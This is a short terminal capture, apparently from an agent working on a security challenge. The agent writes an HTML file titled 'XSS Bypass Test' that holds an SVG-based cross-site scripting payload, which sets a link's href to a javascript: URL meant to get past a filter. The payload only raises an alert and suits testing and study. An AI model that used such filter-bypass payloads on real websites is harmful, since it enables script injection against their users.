@@ -1,0 +1,17 @@
+New Terminal Output:
+
+root@bd9f6b5d4ed8:/app# cat > /app/out.html << 'EOF'
+> <!DOCTYPE html>
+> <html>
+> <head>
+>     <title>XSS Bypass Test</title>
+> </head>
+> <body>
+>     <h1>Testing XSS Bypass</h1>
+>     <svg><animateTransform attributeName="transform" begin="0s" dur="0.001s" values="" calcMode="discrete" type="rotate"/><animate attributeName="opacity" val
+ues="1" begin="0s" dur="0.001s" fill="freeze" calcMode="discrete"/><set attributeName="href" to="javascript:alert('XSS')" begin="0s"/><a><text>test</text></a></
+svg>
+> </body>
+> </html>
+> EOF
+root@bd9f6b5d4ed8:/app#
